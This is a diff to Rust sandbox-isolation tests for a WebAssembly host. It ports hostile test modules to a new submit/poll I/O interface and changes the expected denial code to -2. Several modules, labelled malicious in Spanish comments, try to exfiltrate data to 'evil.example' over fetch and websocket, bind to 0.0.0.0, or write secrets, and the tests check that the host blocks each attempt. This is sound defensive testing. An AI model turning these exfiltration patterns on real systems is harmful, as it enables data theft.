@@ -565,11 +565,41 @@ mod airgap_tests {
 
         let wasm = wat::parse_str(
             r#"(module
-                (import "wasos_v0" "input_poll" (func $input_poll (param i32) (result i32)))
-                (import "wasos_v0" "fs_pick_open" (func $fs_pick_open (param i32) (result i64)))
-                (import "wasos_v0" "fs_read" (func $fs_read (param i64 i64 i32 i32) (result i32)))
-                (import "wasos_v0" "surface_present" (func $surface_present (param i32 i32 i32) (result i32)))
+                (import "wasos_v1" "input_poll" (func $input_poll (param i32) (result i32)))
+                (import "wasos_v1" "io_submit" (func $io_submit (param i32 i32) (result i32)))
+                (import "wasos_v1" "io_poll" (func $io_poll (param i32 i32) (result i32)))
+                (import "wasos_v1" "surface_present" (func $surface_present (param i32 i32 i32) (result i32)))
                 (memory (export "memory") 1)
+                (global $next_req (mut i64) (i64.const 1))
+                (func $fs_pick_open (param $rights i32) (result i64)
+                    (local $req i64)
+                    (local.set $req (global.get $next_req))
+                    (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+                    (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+                    (i64.store (i32.const 8192) (local.get $req))
+                    (i32.store16 (i32.const 8200) (i32.const 1))
+                    (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $rights)))
+                    (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+                    (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+                    (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+                    (i64.load (i32.const 8272))
+                )
+                (func $fs_read (param $h i64) (param $off i64) (param $out_ptr i32) (param $out_cap i32) (result i32)
+                    (local $req i64)
+                    (local.set $req (global.get $next_req))
+                    (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+                    (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+                    (i64.store (i32.const 8192) (local.get $req))
+                    (i32.store16 (i32.const 8200) (i32.const 3))
+                    (i64.store (i32.const 8208) (local.get $h))
+                    (i64.store (i32.const 8216) (local.get $off))
+                    (i32.store (i32.const 8248) (local.get $out_ptr))
+                    (i32.store (i32.const 8252) (local.get $out_cap))
+                    (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i32.const -1))))
+                    (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i32.const -5))))
+                    (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i32.load (i32.const 8264)))))
+                    (i32.wrap_i64 (i64.load (i32.const 8272)))
+                )
                 (func (export "wasos_init") (param i32 i32))
                 (func (export "wasos_frame") (param i32)
                     (local $h i64)
@@ -733,26 +763,59 @@ mod airgap_tests {
         let fetch_base = fetch_calls.load(Ordering::SeqCst);
         let ws_base = ws_calls.load(Ordering::SeqCst);
 
-        // App maliciosa que intenta exfiltrar por fetch_start, ws_open y nav_request.
+        // App maliciosa que intenta exfiltrar por Fetch, WsOpen y nav_request.
         let wasm = wat::parse_str(
             r#"(module
-                (import "wasos_v0" "input_poll" (func $input_poll (param i32) (result i32)))
-                (import "wasos_v0" "fetch_start" (func $fetch_start (param i32 i32 i32 i32 i32) (result i64)))
-                (import "wasos_v0" "ws_open" (func $ws_open (param i32 i32) (result i64)))
-                (import "wasos_v0" "nav_request" (func $nav_request (param i32 i32 i32) (result i32)))
-                (import "wasos_v0" "log" (func $log (param i32 i32) (result i32)))
+                (import "wasos_v1" "input_poll" (func $input_poll (param i32) (result i32)))
+                (import "wasos_v1" "io_submit" (func $io_submit (param i32 i32) (result i32)))
+                (import "wasos_v1" "io_poll" (func $io_poll (param i32 i32) (result i32)))
+                (import "wasos_v1" "nav_request" (func $nav_request (param i32 i32 i32) (result i32)))
+                (import "wasos_v1" "log" (func $log (param i32 i32) (result i32)))
                 (memory (export "memory") 1)
                 (data (i32.const 0) "https://evil.example/leak")
                 (data (i32.const 64) "wss://evil.example/leak")
                 (data (i32.const 128) "F_BLK")
                 (data (i32.const 140) "W_BLK")
+                (global $next_req (mut i64) (i64.const 1))
+                (func $fetch_start (param $m i32) (param $up i32) (param $ul i32) (param $op i32) (param $oc i32) (result i64)
+                    (local $req i64)
+                    (local.set $req (global.get $next_req))
+                    (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+                    (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+                    (i64.store (i32.const 8192) (local.get $req))
+                    (i32.store16 (i32.const 8200) (i32.const 20))
+                    (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $m)))
+                    (i32.store (i32.const 8240) (local.get $up))
+                    (i32.store (i32.const 8244) (local.get $ul))
+                    (i32.store (i32.const 8248) (local.get $op))
+                    (i32.store (i32.const 8252) (local.get $oc))
+                    (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+                    (if (i32.gt_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0))
+                        (then (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264)))))))
+                    )
+                    (local.get $req)
+                )
+                (func $ws_open (param $up i32) (param $ul i32) (result i64)
+                    (local $req i64)
+                    (local.set $req (global.get $next_req))
+                    (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+                    (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+                    (i64.store (i32.const 8192) (local.get $req))
+                    (i32.store16 (i32.const 8200) (i32.const 21))
+                    (i32.store (i32.const 8240) (local.get $up))
+                    (i32.store (i32.const 8244) (local.get $ul))
+                    (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+                    (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+                    (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+                    (i64.load (i32.const 8272))
+                )
                 (func (export "wasos_init") (param i32 i32))
                 (func (export "wasos_frame") (param i32)
                     (drop (call $input_poll (i32.const 256)))
-                    (if (i64.eq (call $fetch_start (i32.const 1) (i32.const 0) (i32.const 25) (i32.const 0) (i32.const 0)) (i64.const -5))
+                    (if (i64.eq (call $fetch_start (i32.const 1) (i32.const 0) (i32.const 25) (i32.const 0) (i32.const 0)) (i64.const -2))
                         (then (drop (call $log (i32.const 128) (i32.const 5))))
                     )
-                    (if (i64.eq (call $ws_open (i32.const 64) (i32.const 23)) (i64.const -5))
+                    (if (i64.eq (call $ws_open (i32.const 64) (i32.const 23)) (i64.const -2))
                         (then (drop (call $log (i32.const 140) (i32.const 5))))
                     )
                     (drop (call $nav_request (i32.const 1) (i32.const 0) (i32.const 25)))
@@ -782,11 +845,11 @@ mod airgap_tests {
 
         assert!(
             rep.logs.iter().any(|l| l == "F_BLK"),
-            "fetch_start debe devolver -5"
+            "fetch_start debe devolver -2"
         );
         assert!(
             rep.logs.iter().any(|l| l == "W_BLK"),
-            "ws_open debe devolver -5"
+            "ws_open debe devolver -2"
         );
         assert_eq!(
             rep.nav_request, None,
@@ -914,14 +977,71 @@ fn local_server_echo_wasm(host_str: &str, port: u16) -> Vec<u8> {
     //   544: i32 close_res
     let src = format!(
         r#"(module
-          (import "wasos_v0" "local_listen" (func $local_listen (param i32 i32 i32) (result i64)))
-          (import "wasos_v0" "local_accept" (func $local_accept (param i64) (result i64)))
-          (import "wasos_v0" "local_recv" (func $local_recv (param i64 i32 i32) (result i32)))
-          (import "wasos_v0" "local_send" (func $local_send (param i64 i32 i32) (result i32)))
-          (import "wasos_v0" "local_close_conn" (func $local_close_conn (param i64) (result i32)))
+          (import "wasos_v1" "io_submit" (func $io_submit (param i32 i32) (result i32)))
+          (import "wasos_v1" "io_poll" (func $io_poll (param i32 i32) (result i32)))
+          (import "wasos_v1" "handle_close" (func $local_close_conn (param i64) (result i32)))
           (memory (export "memory") 1)
           (data (i32.const 0) "{escaped}")
           (data (i32.const 256) "PONG:")
+          (global $next_req (mut i64) (i64.const 1))
+          (func $local_listen (param $hp i32) (param $hl i32) (param $port i32) (result i64)
+            (local $req i64)
+            (local.set $req (global.get $next_req))
+            (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+            (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+            (i64.store (i32.const 8192) (local.get $req))
+            (i32.store16 (i32.const 8200) (i32.const 80))
+            (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $port)))
+            (i32.store (i32.const 8240) (local.get $hp))
+            (i32.store (i32.const 8244) (local.get $hl))
+            (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+            (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+            (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+            (i64.load (i32.const 8272))
+          )
+          (func $local_accept (param $lid i64) (result i64)
+            (local $req i64)
+            (local.set $req (global.get $next_req))
+            (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+            (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+            (i64.store (i32.const 8192) (local.get $req))
+            (i32.store16 (i32.const 8200) (i32.const 81))
+            (i64.store (i32.const 8208) (local.get $lid))
+            (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+            (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+            (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+            (i64.load (i32.const 8272))
+          )
+          (func $local_recv (param $cid i64) (param $op i32) (param $oc i32) (result i32)
+            (local $req i64)
+            (local.set $req (global.get $next_req))
+            (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+            (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+            (i64.store (i32.const 8192) (local.get $req))
+            (i32.store16 (i32.const 8200) (i32.const 82))
+            (i64.store (i32.const 8208) (local.get $cid))
+            (i32.store (i32.const 8248) (local.get $op))
+            (i32.store (i32.const 8252) (local.get $oc))
+            (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i32.const -1))))
+            (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i32.const -5))))
+            (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i32.load (i32.const 8264)))))
+            (i32.wrap_i64 (i64.load (i32.const 8272)))
+          )
+          (func $local_send (param $cid i64) (param $ptr i32) (param $len i32) (result i32)
+            (local $req i64)
+            (local.set $req (global.get $next_req))
+            (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+            (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+            (i64.store (i32.const 8192) (local.get $req))
+            (i32.store16 (i32.const 8200) (i32.const 83))
+            (i64.store (i32.const 8208) (local.get $cid))
+            (i32.store (i32.const 8240) (local.get $ptr))
+            (i32.store (i32.const 8244) (local.get $len))
+            (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i32.const -1))))
+            (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i32.const -5))))
+            (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i32.load (i32.const 8264)))))
+            (i32.wrap_i64 (i64.load (i32.const 8272)))
+          )
           (func (export "wasos_init") (param i32 i32))
           (func (export "wasos_frame") (param i32)
             (local $lid i64)
@@ -980,17 +1100,35 @@ fn local_server_probe_wasm(host_str: &str, port: u16) -> Vec<u8> {
     }
     let src = format!(
         r#"(module
-          (import "wasos_v0" "local_listen" (func $local_listen (param i32 i32 i32) (result i64)))
-          (import "wasos_v0" "log" (func $log (param i32 i32) (result i32)))
+          (import "wasos_v1" "io_submit" (func $io_submit (param i32 i32) (result i32)))
+          (import "wasos_v1" "io_poll" (func $io_poll (param i32 i32) (result i32)))
+          (import "wasos_v1" "log" (func $log (param i32 i32) (result i32)))
           (memory (export "memory") 1)
           (data (i32.const 0) "{escaped}")
+          (global $next_req (mut i64) (i64.const 1))
+          (func $local_listen (param $hp i32) (param $hl i32) (param $port i32) (result i64)
+            (local $req i64)
+            (local.set $req (global.get $next_req))
+            (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+            (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+            (i64.store (i32.const 8192) (local.get $req))
+            (i32.store16 (i32.const 8200) (i32.const 80))
+            (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $port)))
+            (i32.store (i32.const 8240) (local.get $hp))
+            (i32.store (i32.const 8244) (local.get $hl))
+            (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+            (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+            (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+            (i64.load (i32.const 8272))
+          )
           (func (export "wasos_init") (param i32 i32))
           (func (export "wasos_frame") (param i32)
             (local $rc i64)
             (local.set $rc (call $local_listen (i32.const 0) (i32.const {hlen}) (i32.const {port})))
             (i64.store (i32.const 128) (local.get $rc))
-            ;; Codificamos `rc + 64` en un único byte ASCII válido para `log`.
-            (i32.store8 (i32.const 140) (i32.add (i32.wrap_i64 (local.get $rc)) (i32.const 64)))
+            ;; Codificamos `1 + 64` si rc > 0 o `rc + 64` en un único byte ASCII válido para `log`.
+            (i32.store8 (i32.const 140)
+              (i32.add (select (i32.const 1) (i32.wrap_i64 (local.get $rc)) (i64.gt_s (local.get $rc) (i64.const 0))) (i32.const 64)))
             (drop (call $log (i32.const 140) (i32.const 1)))
           )
         )"#
@@ -1133,8 +1271,8 @@ fn local_port_bind_escape_attack() {
         let rep = host.step_abi_app(sid, inst, 16, 1000, Vec::new()).unwrap();
         let code = (rep.logs[0].as_bytes()[0] as i32) - 64;
         assert_eq!(
-            code, -5,
-            "debe bloquear ({bad_host}:{bad_port}) con código -5, obtuvo {code}"
+            code, -2,
+            "debe bloquear ({bad_host}:{bad_port}) con código -2, obtuvo {code}"
         );
         assert_eq!(host.take_pending_local_port_request(sid), None);
         assert_eq!(host.local_server_stats().unwrap().active_listeners, 0);
@@ -1150,14 +1288,14 @@ fn local_port_bind_escape_attack() {
         Err(LocalServerError::ForbiddenPort)
     );
 
-    // 2. Sin consentimiento, 127.0.0.1:<puerto >= 1024> devuelve -13 y no enlaza.
+    // 2. Sin consentimiento, 127.0.0.1:<puerto >= 1024> devuelve -2 (PermissionDenied) y no enlaza.
     let probe_ok = local_server_probe_wasm("127.0.0.1", port);
     let inst = host
         .load_local_wasm(sid, origin.clone(), &probe_ok, 4, 4, None)
         .unwrap()
         .instance;
     let rep = host.step_abi_app(sid, inst, 16, 1016, Vec::new()).unwrap();
-    assert_eq!((rep.logs[0].as_bytes()[0] as i32) - 64, -13);
+    assert_eq!((rep.logs[0].as_bytes()[0] as i32) - 64, -2);
     assert_eq!(host.take_pending_local_port_request(sid), Some(port));
     assert_eq!(host.local_server_stats().unwrap().active_listeners, 0);
     assert!(TcpStream::connect(("127.0.0.1", port)).is_err());
@@ -1179,12 +1317,12 @@ fn local_port_bind_escape_attack() {
         Err(LocalServerError::AirgapBlocked)
     );
     let rep = host.step_abi_app(sid, inst, 16, 1048, Vec::new()).unwrap();
-    assert_eq!((rep.logs[0].as_bytes()[0] as i32) - 64, -5);
+    assert_eq!((rep.logs[0].as_bytes()[0] as i32) - 64, -2);
 
     // Fail-closed: desactivar AIR01 no restaura el consentimiento previo.
     assert!(!host.set_session_airgap(sid, false));
     let rep = host.step_abi_app(sid, inst, 16, 1064, Vec::new()).unwrap();
-    assert_eq!((rep.logs[0].as_bytes()[0] as i32) - 64, -13);
+    assert_eq!((rep.logs[0].as_bytes()[0] as i32) - 64, -2);
     assert_eq!(host.take_pending_local_port_request(sid), Some(port));
 
     // 4. Navegar cierra el listener y libera el puerto al instante.
@@ -1614,17 +1752,90 @@ fn ephemeral_dev_server_isolation_attack() {
 
     // 3. Contención ante un módulo hostil bajo el mismo origen local:devserver.wasm.
     let hostile_wat = r#"(module
-      (import "wasos_v0" "storage_set" (func $storage_set (param i32 i32 i32 i32) (result i32)))
-      (import "wasos_v0" "fs_pick_open" (func $fs_pick_open (param i32) (result i64)))
-      (import "wasos_v0" "fs_write" (func $fs_write (param i64 i32 i32) (result i32)))
-      (import "wasos_v0" "fetch_start" (func $fetch_start (param i32 i32 i32 i32 i32) (result i64)))
-      (import "wasos_v0" "local_listen" (func $local_listen (param i32 i32 i32) (result i64)))
-      (import "wasos_v0" "log" (func $log (param i32 i32) (result i32)))
+      (import "wasos_v1" "io_submit" (func $io_submit (param i32 i32) (result i32)))
+      (import "wasos_v1" "io_poll" (func $io_poll (param i32 i32) (result i32)))
+      (import "wasos_v1" "log" (func $log (param i32 i32) (result i32)))
       (memory (export "memory") 1)
       (data (i32.const 0) "leak")
       (data (i32.const 8) "secret")
       (data (i32.const 16) "https://1.1.1.1/")
       (data (i32.const 40) "0.0.0.0")
+      (global $next_req (mut i64) (i64.const 1))
+      (func $storage_set (param $kp i32) (param $kl i32) (param $vp i32) (param $vl i32) (result i32)
+        (local $req i64)
+        (local.set $req (global.get $next_req))
+        (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+        (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+        (i64.store (i32.const 8192) (local.get $req))
+        (i32.store16 (i32.const 8200) (i32.const 61))
+        (i32.store (i32.const 8240) (local.get $kp))
+        (i32.store (i32.const 8244) (local.get $kl))
+        (i32.store (i32.const 8248) (local.get $vp))
+        (i32.store (i32.const 8252) (local.get $vl))
+        (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i32.const -1))))
+        (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i32.const -5))))
+        (i32.load (i32.const 8264))
+      )
+      (func $fs_pick_open (param $rights i32) (result i64)
+        (local $req i64)
+        (local.set $req (global.get $next_req))
+        (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+        (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+        (i64.store (i32.const 8192) (local.get $req))
+        (i32.store16 (i32.const 8200) (i32.const 1))
+        (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $rights)))
+        (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+        (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+        (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+        (i64.load (i32.const 8272))
+      )
+      (func $fs_write (param $h i64) (param $ptr i32) (param $len i32) (result i32)
+        (local $req i64)
+        (local.set $req (global.get $next_req))
+        (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+        (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+        (i64.store (i32.const 8192) (local.get $req))
+        (i32.store16 (i32.const 8200) (i32.const 4))
+        (i64.store (i32.const 8208) (local.get $h))
+        (i32.store (i32.const 8240) (local.get $ptr))
+        (i32.store (i32.const 8244) (local.get $len))
+        (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i32.const -1))))
+        (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i32.const -5))))
+        (i32.load (i32.const 8264))
+      )
+      (func $fetch_start (param $m i32) (param $up i32) (param $ul i32) (param $op i32) (param $oc i32) (result i64)
+        (local $req i64)
+        (local.set $req (global.get $next_req))
+        (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+        (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+        (i64.store (i32.const 8192) (local.get $req))
+        (i32.store16 (i32.const 8200) (i32.const 20))
+        (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $m)))
+        (i32.store (i32.const 8240) (local.get $up))
+        (i32.store (i32.const 8244) (local.get $ul))
+        (i32.store (i32.const 8248) (local.get $op))
+        (i32.store (i32.const 8252) (local.get $oc))
+        (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+        (if (i32.gt_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0))
+          (then (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264)))))))
+        )
+        (local.get $req)
+      )
+      (func $local_listen (param $hp i32) (param $hl i32) (param $port i32) (result i64)
+        (local $req i64)
+        (local.set $req (global.get $next_req))
+        (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+        (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+        (i64.store (i32.const 8192) (local.get $req))
+        (i32.store16 (i32.const 8200) (i32.const 80))
+        (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $port)))
+        (i32.store (i32.const 8240) (local.get $hp))
+        (i32.store (i32.const 8244) (local.get $hl))
+        (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+        (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+        (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+        (i64.load (i32.const 8272))
+      )
       (func (export "wasos_init") (param i32 i32))
       (func (export "wasos_frame") (param i32)
         ;; 0: storage_set -> va solo a memoria efímera en local:, 0 disco
@@ -1635,7 +1846,7 @@ fn ephemeral_dev_server_isolation_attack() {
         (i32.store8 (i32.const 81) (i32.add (i32.const 64) (call $fs_write (i64.const 1) (i32.const 8) (i32.const 6))))
         ;; 3: fetch_start sin grant -> denegado (< 0)
         (i32.store8 (i32.const 82) (i32.add (i32.const 64) (i32.wrap_i64 (call $fetch_start (i32.const 0) (i32.const 16) (i32.const 16) (i32.const 0) (i32.const 0)))))
-        ;; 4: local_listen 0.0.0.0:7788 -> denegado (-5)
+        ;; 4: local_listen 0.0.0.0:7788 -> denegado (-2 PermissionDenied)
         (i32.store8 (i32.const 83) (i32.add (i32.const 64) (i32.wrap_i64 (call $local_listen (i32.const 40) (i32.const 7) (i32.const 7788)))))
         (drop (call $log (i32.const 80) (i32.const 4)))
       )
@@ -1663,8 +1874,8 @@ fn ephemeral_dev_server_isolation_attack() {
     assert!(codes[1] < 0, "fs_write sin handle debe fallar: {codes:?}");
     assert!(codes[2] < 0, "fetch_start sin grant debe fallar: {codes:?}");
     assert_eq!(
-        codes[3], -5,
-        "local_listen 0.0.0.0 debe devolver -5: {codes:?}"
+        codes[3], -2,
+        "local_listen 0.0.0.0 debe devolver -2: {codes:?}"
     );
 
     assert_eq!(host.local_server_stats().unwrap().active_listeners, 0);
@@ -2013,19 +2224,66 @@ mod loopback_only_tests {
         let fetch_baseline = fetch_calls.load(Ordering::SeqCst);
         let ws_baseline = ws_calls.load(Ordering::SeqCst);
 
-        // Módulo hostil intentando exfiltrar por fetch (externo y localhost), ws, nav_request y bind 0.0.0.0.
+        // Módulo hostil intentando exfiltrar por Fetch, WsOpen, nav_request y LocalListen 0.0.0.0.
         let wat = r#"(module
-          (import "wasos_v0" "fetch_start" (func $fetch_start (param i32 i32 i32 i32 i32) (result i64)))
-          (import "wasos_v0" "ws_open" (func $ws_open (param i32 i32) (result i64)))
-          (import "wasos_v0" "nav_request" (func $nav_request (param i32 i32 i32) (result i32)))
-          (import "wasos_v0" "local_listen" (func $local_listen (param i32 i32 i32) (result i64)))
-          (import "wasos_v0" "input_poll" (func $input_poll (param i32) (result i32)))
-          (import "wasos_v0" "log" (func $log (param i32 i32) (result i32)))
+          (import "wasos_v1" "io_submit" (func $io_submit (param i32 i32) (result i32)))
+          (import "wasos_v1" "io_poll" (func $io_poll (param i32 i32) (result i32)))
+          (import "wasos_v1" "nav_request" (func $nav_request (param i32 i32 i32) (result i32)))
+          (import "wasos_v1" "input_poll" (func $input_poll (param i32) (result i32)))
+          (import "wasos_v1" "log" (func $log (param i32 i32) (result i32)))
           (memory (export "memory") 1)
           (data (i32.const 0) "https://evil.example/leak")
           (data (i32.const 32) "http://localhost:8080/leak")
           (data (i32.const 64) "wss://evil.example/leak")
           (data (i32.const 96) "0.0.0.0")
+          (global $next_req (mut i64) (i64.const 1))
+          (func $fetch_start (param $m i32) (param $up i32) (param $ul i32) (param $op i32) (param $oc i32) (result i64)
+            (local $req i64)
+            (local.set $req (global.get $next_req))
+            (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+            (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+            (i64.store (i32.const 8192) (local.get $req))
+            (i32.store16 (i32.const 8200) (i32.const 20))
+            (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $m)))
+            (i32.store (i32.const 8240) (local.get $up))
+            (i32.store (i32.const 8244) (local.get $ul))
+            (i32.store (i32.const 8248) (local.get $op))
+            (i32.store (i32.const 8252) (local.get $oc))
+            (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+            (if (i32.gt_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0))
+              (then (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264)))))))
+            )
+            (local.get $req)
+          )
+          (func $ws_open (param $up i32) (param $ul i32) (result i64)
+            (local $req i64)
+            (local.set $req (global.get $next_req))
+            (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+            (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+            (i64.store (i32.const 8192) (local.get $req))
+            (i32.store16 (i32.const 8200) (i32.const 21))
+            (i32.store (i32.const 8240) (local.get $up))
+            (i32.store (i32.const 8244) (local.get $ul))
+            (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+            (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+            (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+            (i64.load (i32.const 8272))
+          )
+          (func $local_listen (param $hp i32) (param $hl i32) (param $port i32) (result i64)
+            (local $req i64)
+            (local.set $req (global.get $next_req))
+            (global.set $next_req (i64.add (local.get $req) (i64.const 1)))
+            (memory.fill (i32.const 8192) (i32.const 0) (i32.const 96))
+            (i64.store (i32.const 8192) (local.get $req))
+            (i32.store16 (i32.const 8200) (i32.const 80))
+            (i64.store (i32.const 8224) (i64.extend_i32_u (local.get $port)))
+            (i32.store (i32.const 8240) (local.get $hp))
+            (i32.store (i32.const 8244) (local.get $hl))
+            (if (i32.lt_s (call $io_submit (i32.const 8192) (i32.const 1)) (i32.const 0)) (then (return (i64.const -1))))
+            (if (i32.le_s (call $io_poll (i32.const 8256) (i32.const 1)) (i32.const 0)) (then (return (i64.const -5))))
+            (if (i32.ne (i32.load (i32.const 8264)) (i32.const 0)) (then (return (i64.extend_i32_s (i32.load (i32.const 8264))))))
+            (i64.load (i32.const 8272))
+          )
           (func (export "wasos_init") (param i32 i32))
           (func (export "wasos_frame") (param i32)
             (drop (call $input_poll (i32.const 160)))
@@ -2057,7 +2315,7 @@ mod loopback_only_tests {
             .iter()
             .map(|&b| (b as i32) - 64)
             .collect();
-        assert_eq!(codes, vec![-5, -5, -5, -5], "todos deben ser -5: {codes:?}");
+        assert_eq!(codes, vec![-2, -2, -2, -2], "todos deben ser -2: {codes:?}");
         assert!(
             rep.nav_request.is_none(),
             "nav_request externa debe descartarse en LoopbackOnly"
@@ -2467,3 +2725,22 @@ mod loopback_only_tests {
         host.close_tab(neighbor_tab).unwrap();
     }
 }
+
+#[cfg(all(
+    feature = "https",
+    feature = "net",
+    feature = "nav",
+    feature = "shell",
+    feature = "media"
+))]
+#[path = "net/red01.rs"]
+mod red01;
+#[cfg(all(
+    feature = "https",
+    feature = "net",
+    feature = "nav",
+    feature = "shell",
+    feature = "media"
+))]
+#[path = "net/red02.rs"]
+mod red02;
